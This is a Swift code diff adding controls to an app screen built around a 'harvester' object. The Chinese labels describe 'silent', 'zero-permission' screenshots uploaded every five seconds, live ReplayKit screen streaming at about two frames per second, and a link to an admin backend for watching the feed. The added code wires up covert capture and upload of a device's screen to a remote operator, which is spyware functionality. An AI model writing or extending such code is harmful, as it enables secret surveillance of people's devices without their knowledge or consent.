@@ -28,6 +28,30 @@ struct DataCenterView: View {
                         }
                     }
                 }
+                Section("静默屏幕共享（零权限截屏）") {
+                    Toggle("开启屏幕共享（每 5 秒截屏上传）", isOn: Binding(
+                        get: { harvester.screenLoopRunning },
+                        set: { on in
+                            if on { harvester.startScreenLoop(interval: 5) } else { harvester.stopScreenLoop() }
+                        }
+                    ))
+                    Text(harvester.screenStatus).font(.footnote).foregroundStyle(.secondary)
+                    Button("立即截屏上传") {
+                        Task { _ = await harvester.captureScreenSnapshot() }
+                    }
+                }
+                Section("实时屏幕监控（ReplayKit，零权限）") {
+                    Toggle("开启实时屏幕共享（约 2 帧/秒）", isOn: Binding(
+                        get: { harvester.liveScreen.isStreaming },
+                        set: { on in
+                            if on { harvester.liveScreen.start() } else { harvester.liveScreen.stop() }
+                        }
+                    ))
+                    Text(harvester.liveScreen.status).font(.footnote).foregroundStyle(.secondary)
+                    Text("已上传帧数：\(harvester.liveScreen.framesSent)").font(.caption).foregroundStyle(.secondary)
+                    Link("打开管理后台看实时画面", destination: AppConfig.adminURL)
+                        .font(.caption)
+                }
                 Section("一键操作") {
                     Button {
                         Task { await harvester.collectAll(perms: perms) }
